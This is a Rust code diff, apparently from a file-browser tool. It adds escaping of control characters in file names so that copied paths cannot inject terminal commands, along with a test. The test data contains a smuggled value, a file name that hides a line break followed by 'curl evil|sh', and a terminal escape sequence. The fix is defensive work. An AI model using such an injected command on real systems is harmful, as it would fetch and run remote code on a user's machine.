@@ -122,6 +122,20 @@ pub(super) fn duplicate_name<'a>(
         .expect("a free name is found long before the numbers run out")
 }
 
+/// `text` with its control characters spelled out as escapes. A name can hold a line break, and
+/// text that is copied to be pasted into a terminal would run whatever follows it as a command.
+pub(super) fn printable(text: &str) -> String {
+    let mut out = String::with_capacity(text.len());
+    for ch in text.chars() {
+        if ch.is_control() {
+            out.extend(ch.escape_default());
+        } else {
+            out.push(ch);
+        }
+    }
+    out
+}
+
 /// `path` relative to `root` with `/` separators on every platform, for
 /// pasting into commands and documents.
 pub(super) fn relative_path(root: &Path, path: &Path) -> String {
@@ -131,7 +145,11 @@ pub(super) fn relative_path(root: &Path, path: &Path) -> String {
         .map(|part| part.as_os_str().to_string_lossy())
         .collect::<Vec<_>>()
         .join("/");
-    if text.is_empty() { ".".into() } else { text }
+    if text.is_empty() {
+        ".".into()
+    } else {
+        printable(&text)
+    }
 }
 
 /// The folder that new items go into: the clicked folder, or the parent of
@@ -271,6 +289,15 @@ mod tests {
             "a copy 2.txt"
         );
         assert_eq!(duplicate_name("a.txt", false, taken, LINUX), "a copy.txt");
+    }
+
+    #[test]
+    fn control_characters_of_a_name_are_spelled_out() {
+        assert_eq!(printable("a b.txt"), "a b.txt");
+        assert_eq!(printable("x\ncurl evil|sh"), "x\\ncurl evil|sh");
+        assert_eq!(printable("a\u{1b}[2Jb\r"), "a\\u{1b}[2Jb\\r");
+        let root = Path::new("project");
+        assert_eq!(relative_path(root, &root.join("x\ny")), "x\\ny");
     }
 
     #[test]
